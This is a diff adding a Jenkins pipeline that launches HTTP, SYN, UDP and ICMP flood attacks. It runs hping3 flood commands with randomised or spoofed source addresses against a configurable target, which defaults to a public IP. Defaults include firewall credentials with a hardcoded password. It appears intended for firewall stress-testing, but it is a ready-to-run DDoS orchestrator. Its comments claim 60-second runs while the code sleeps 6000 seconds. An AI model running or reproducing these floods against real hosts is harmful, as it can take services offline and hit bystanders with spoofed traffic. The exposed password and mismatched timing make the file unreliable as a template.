@@ -1,0 +1,377 @@
+pipeline {
+    // Run on DDoS-Master node
+    //agent { label "DDoS-Master" }
+    agent any
+    
+    // Environment variables
+    environment {
+        BASE_PATH = "src/DDOS"
+        HTTP_ATTACK_PATH = "${BASE_PATH}/HTTP_DDOS_Attack"
+        LOG_RETENTION_DAYS = "7"
+    }
+    
+    // Build parameters
+    parameters {
+        // Attack type selection
+        booleanParam(name: 'HTTP_DDOS_Attack', defaultValue: false, description: 'Enable HTTP DDoS Attack')
+        booleanParam(name: 'SYN_Flood_Attack', defaultValue: false, description: 'Enable SYN Flood Attack')
+        booleanParam(name: 'UDP_Flood_Attack', defaultValue: false, description: 'Enable UDP Flood Attack')
+        booleanParam(name: 'ICMP_Flood_Attack', defaultValue: false, description: 'Enable ICMP Flood Attack')
+        
+        // Target configuration
+        string(name: 'Target_ip', defaultValue: '138.201.0.1', description: 'Target IP address')
+        string(name: 'Target_port', defaultValue: '80', description: 'Target port (1-65535)')
+        
+        // Username
+        string(name: 'Firewall_Username', defaultValue: 'admin', description: 'Firewall username')
+        
+        // Credentials (password type, hidden in UI)
+        password(name: 'Firewall_Password', defaultValue: '123qwe!@#QWE', description: 'Firewall password')
+        
+        // Advanced options
+        booleanParam(name: 'CLEAN_WORKSPACE', defaultValue: true, description: 'Clean workspace before build')
+        booleanParam(name: 'SAVE_LOGS', defaultValue: true, description: 'Save log files')
+    }
+    
+    stages {
+        // Stage 1: Parameter validation
+        stage('Parameter Validation') {
+            steps {
+                script {
+                    // Get parameter values using uppercase names (matching the parameter definitions)
+                    def targetIp = params.Target_ip
+                    def targetPort = params.Target_port
+                    def username = params.Firewall_Username
+                    def password = params.Firewall_Password
+                    
+                    // Validate IP format using regex pattern
+                    def ipPattern = /^(\d{1,3}\.){3}\d{1,3}$/
+                    if (!(targetIp ==~ ipPattern)) {
+                        error("❌ Invalid IP address format: ${targetIp}")
+                    }
+                    
+                    // Validate each octet is between 0-255
+                    def ipParts = targetIp.split('\\.')
+                    for (part in ipParts) {
+                        def num = part.toInteger()
+                        if (num < 0 || num > 255) {
+                            error("❌ Invalid IP address: ${targetIp} - each octet must be between 0-255")
+                        }
+                    }
+                    
+                    // Validate port range
+                    if (targetPort) {
+                        def port = targetPort.toInteger()
+                        if (port < 1 || port > 65535) {
+                            error("❌ Port number must be between 1-65535: ${targetPort}")
+                        }
+                    }
+                    
+                    // Check at least one attack type is selected
+                    def attacksSelected = params.HTTP_DDOS_Attack || 
+                                        params.SYN_Flood_Attack || 
+                                        params.UDP_Flood_Attack || 
+                                        params.ICMP_Flood_Attack
+                    if (!attacksSelected) {
+                        error("❌ Please select at least one attack type!")
+                    }
+                    
+                    // Store validated parameters in environment variables for later use
+                    env.TARGET_IP = targetIp
+                    env.TARGET_PORT = targetPort
+                    env.FIREWALL_USERNAME = username
+                    env.FIREWALL_PASSWORD = password
+                    
+                    echo "✅ Parameter validation passed"
+                    echo "Target IP: ${env.TARGET_IP}"
+                    echo "Target Port: ${env.TARGET_PORT}"
+                    echo "Username: ${env.FIREWALL_USERNAME}"
+                    echo "Selected attacks: ${getSelectedAttacks()}"
+                }
+            }
+        }
+        
+        // Stage 2: Checkout code from Git repository via HTTP with Personal Access Token
+stage('Checkout Code') {
+    steps {
+        echo "📦 Pulling code from GitLab using HTTP + Personal Access Token..."
+        
+        script {
+            // Clean workspace if the option is enabled
+            if (params.CLEAN_WORKSPACE) {
+                cleanWs()
+                echo "🧹 Workspace cleaned"
+            }
+        }
+        
+        dir('src') {
+            checkout([
+                $class: 'GitSCM',
+                branches: [[name: '*/master']],
+                extensions: [],
+                userRemoteConfigs: [[
+                    credentialsId: 'jenkinsnode-http-read-repo',  // gitlab generate jenkinsnode-http-read-repo
+                    url: 'http://10.7.1.41/yhou/yhou-python-scripts.git'  // http url
+                ]]
+            ])
+        }
+        echo "✅ Code checkout completed"
+    }
+}
+        
+        /*
+        // Stage 3: Check runtime environment and dependencies
+        stage('Environment Check') {
+            steps {
+                script {
+                    echo "🔍 Checking environment dependencies..."
+                    
+                    // Check Python3 installation
+                    sh 'python3 --version'
+                    
+                    // Check pip3 installation
+                    sh 'pip3 --version'
+                    
+                    // Check required Python packages
+                    sh 'pip3 list | grep -E "requests|urllib3" || echo "⚠️ Required packages may be missing"'
+                    
+                    // Check hping3 installation (required for SYN/UDP/ICMP floods)
+                    sh 'which hping3 || echo "⚠️ hping3 not installed"'
+                    
+                    // Check sudo privileges for hping3 (required for raw socket operations)
+                    sh 'sudo -n hping3 --version 2>/dev/null || echo "⚠️ sudo may be required for hping3"'
+                    
+                    // Display code directory structure for debugging
+                    sh "ls -la ${WORKSPACE}/src/DDOS/ 2>/dev/null || echo 'DDOS directory not found'"
+                    
+                    echo "✅ Environment check completed"
+                }
+            }
+        }
+        
+        // Stage 4: Install Python dependencies
+        stage('Install Dependencies') {
+            when {
+                expression { params.HTTP_DDOS_Attack == true }
+            }
+            steps {
+                script {
+                    echo "📦 Installing Python dependencies..."
+                    sh """
+                        pip3 install --user requests urllib3 --quiet
+                        echo "✅ Dependencies installed"
+                    """
+                }
+            }
+        }
+        
+    */
+        // Stage 5: Execute attacks in parallel
+        stage('Execute Attacks') {
+            parallel {
+                // HTTP DDoS Attack - Application layer attack
+                stage('HTTP DDoS Attack') {
+                    when {
+                        expression { params.HTTP_DDOS_Attack == true }
+                    }
+                    steps {
+                        script {
+                            // Catch errors without failing the entire build
+                            catchError(buildResult: 'UNSTABLE', stageResult: 'UNSTABLE') {
+                                sh """
+                                    echo "🔥 Starting HTTP DDoS Attack..."
+                                    echo "Target: ${env.TARGET_IP}:${env.TARGET_PORT}"
+                                    echo "Username: ${env.FIREWALL_USERNAME}"
+                                    
+                                    cd ${WORKSPACE}/${HTTP_ATTACK_PATH}
+                                    
+                                    # Verify Master.py exists before execution
+                                    if [ ! -f "Master.py" ]; then
+                                        echo "❌ Master.py not found in ${WORKSPACE}/${HTTP_ATTACK_PATH}"
+                                        ls -la
+                                        exit 1
+                                    fi
+                                    
+                                    # Execute HTTP DDoS attack with firewall authentication
+                                    python3 Master.py \\
+                                        --ip ${env.TARGET_IP} \\
+                                        --port ${env.TARGET_PORT} \\
+                                        --username ${env.FIREWALL_USERNAME} \\
+                                        --password '${env.FIREWALL_PASSWORD}' \\
+                                        > http_ddos.log 2>&1
+                                    
+                                    echo "✅ HTTP DDoS Attack completed"
+                                    
+                                    # Display last 20 lines of log for visibility
+                                    tail -20 http_ddos.log
+                                """
+                            }
+                        }
+                    }
+                }
+                
+                // SYN Flood Attack - TCP half-open attack
+                stage('SYN Flood Attack') {
+                    when {
+                        expression { params.SYN_Flood_Attack == true }
+                    }
+                    steps {
+                        script {
+                            catchError(buildResult: 'UNSTABLE', stageResult: 'UNSTABLE') {
+                                sh """
+                                    echo "🔥 Starting SYN Flood Attack..."
+                                    echo "Target: ${env.TARGET_IP}:${env.TARGET_PORT}"
+                                    
+                                    cd ${WORKSPACE}/${BASE_PATH}
+                                    
+                                    # Launch SYN flood with random source IPs
+                                    sudo hping3 -c 10000 -d 120 -S -w 64 -p ${env.TARGET_PORT} \\
+                                        --flood --rand-source ${env.TARGET_IP} > syn_flood.log 2>&1 &
+                                    
+                                    # Capture process ID for later cleanup
+                                    HPING3_PID=\$!
+                                    echo "hping3 PID: \$HPING3_PID"
+                                    
+                                    # Run for 60 seconds then terminate
+                                    sleep 6000
+                                    sudo kill -9 \$HPING3_PID 2>/dev/null || echo "Process already finished"
+                                    
+                                    echo "✅ SYN Flood Attack completed (60 seconds)"
+                                """
+                            }
+                        }
+                    }
+                }
+                
+                // UDP Flood Attack - Connectionless flooding attack
+                stage('UDP Flood Attack') {
+                    when {
+                        expression { params.UDP_Flood_Attack == true }
+                    }
+                    steps {
+                        script {
+                            catchError(buildResult: 'UNSTABLE', stageResult: 'UNSTABLE') {
+                                sh """
+                                    echo "🔥 Starting UDP Flood Attack..."
+                                    echo "Target: ${env.TARGET_IP}:${env.TARGET_PORT}"
+                                    
+                                    cd ${WORKSPACE}/${BASE_PATH}
+                                    
+                                    # Launch UDP flood with random source IPs
+                                    sudo hping3 -c 100000 -d 120 -w 64 -p ${env.TARGET_PORT} \\
+                                        --udp --flood --rand-source ${env.TARGET_IP} > udp_flood.log 2>&1 &
+                                    
+                                    HPING3_PID=\$!
+                                    echo "hping3 PID: \$HPING3_PID"
+                                    
+                                    # Run for 60 seconds then terminate
+                                    sleep 6000
+                                    sudo kill -9 \$HPING3_PID 2>/dev/null || echo "Process already finished"
+                                    
+                                    echo "✅ UDP Flood Attack completed (60 seconds)"
+                                """
+                            }
+                        }
+                    }
+                }
+                
+                // ICMP Flood Attack - Ping flood attack
+                stage('ICMP Flood Attack') {
+                    when {
+                        expression { params.ICMP_Flood_Attack == true }
+                    }
+                    steps {
+                        script {
+                            catchError(buildResult: 'UNSTABLE', stageResult: 'UNSTABLE') {
+                                sh """
+                                    echo "🔥 Starting ICMP Flood Attack..."
+                                    echo "Target: ${env.TARGET_IP}"
+                                    
+                                    cd ${WORKSPACE}/${BASE_PATH}
+                                    
+                                    # Launch ICMP flood (ping flood)
+                                    sudo hping3 -q -n -a 10.0.0.1 --id 0 --icmp -d 56 \\
+                                        --flood ${env.TARGET_IP} > icmp_flood.log 2>&1 &
+                                    
+                                    HPING3_PID=\$!
+                                    echo "hping3 PID: \$HPING3_PID"
+                                    
+                                    # Run for 60 seconds then terminate
+                                    sleep 6000
+                                    sudo kill -9 \$HPING3_PID 2>/dev/null || echo "Process already finished"
+                                    
+                                    echo "✅ ICMP Flood Attack completed "
+                                """
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
+    
+    // Post-build actions - always executed regardless of build outcome
+    post {
+        always {
+            script {
+                echo "📝 Collecting build information..."
+                
+                // Archive log files if the option is enabled
+                if (params.SAVE_LOGS) {
+                    archiveArtifacts artifacts: '**/*.log', 
+                                       allowEmptyArchive: true,
+                                       fingerprint: true
+                    echo "📁 Log files archived"
+                }
+                
+                // Print build summary
+                println "=" * 60
+                println "Build Summary"
+                println "=" * 60
+                println "Job Name: ${env.JOB_NAME}"
+                println "Build Number: ${env.BUILD_NUMBER}"
+                println "Node: ${env.NODE_NAME}"
+                println "Workspace: ${env.WORKSPACE}"
+                println "Target: ${env.TARGET_IP}:${env.TARGET_PORT}"
+                println "Selected Attacks: ${getSelectedAttacks()}"
+                println "Triggered By: ${env.BUILD_USER_ID ?: 'unknown'}"
+                println "=" * 60
+            }
+        }
+        
+        // Executed when build succeeds
+        success {
+            echo "🎉 All selected attacks executed successfully!"
+        }
+        
+        // Executed when build fails
+        failure {
+            echo "❌ Build failed! Please check logs above."
+        }
+        
+        // Executed when build is unstable (some attacks failed)
+        unstable {
+            echo "⚠️ Some attacks failed partially! Check individual attack logs."
+        }
+        
+        // Executed at the very end for cleanup
+        cleanup {
+            script {
+                echo "🧹 Cleaning up processes..."
+                // Kill any remaining hping3 processes that might be left running
+                sh 'sudo pkill -9 hping3 2>/dev/null || echo "No hping3 processes to clean"'
+                echo "✅ Cleanup completed"
+            }
+        }
+    }
+}
+
+// Helper function: Get list of selected attacks as a formatted string
+def getSelectedAttacks() {
+    def selected = []
+    if (params.HTTP_DDOS_Attack) selected.add("HTTP")
+    if (params.SYN_Flood_Attack) selected.add("SYN")
+    if (params.UDP_Flood_Attack) selected.add("UDP")
+    if (params.ICMP_Flood_Attack) selected.add("ICMP")
+    return selected.isEmpty() ? "None" : selected.join(", ")
+}
